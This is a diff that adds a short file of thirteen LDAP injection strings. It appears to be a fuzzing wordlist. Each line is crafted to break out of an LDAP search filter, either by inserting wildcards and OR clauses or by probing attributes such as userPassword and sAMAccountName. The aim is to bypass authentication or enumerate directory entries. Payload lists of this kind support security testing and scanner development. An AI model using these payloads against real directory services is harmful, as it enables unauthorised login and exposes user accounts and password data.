@@ -1,0 +1,13 @@
+*)(uid=*))(|(uid=*
+*)(|(objectclass=*))
+admin)(&(password=*)
+admin*)((|userPassword=*)
+*)(&(objectClass=user)(sAMAccountName=*
+(&(uid=admin)(!(&(1=0)(userPassword=q))))
+*(|(objectclass=*))
+userPassword:2.5.13.18:=123
+cn:dn:2.4.6.8.10:=Dino
+x*)(|(cn=*)
+*)(mail=*
+(|(uid=*)(cn=*))
+admin)(!(objectClass=void))
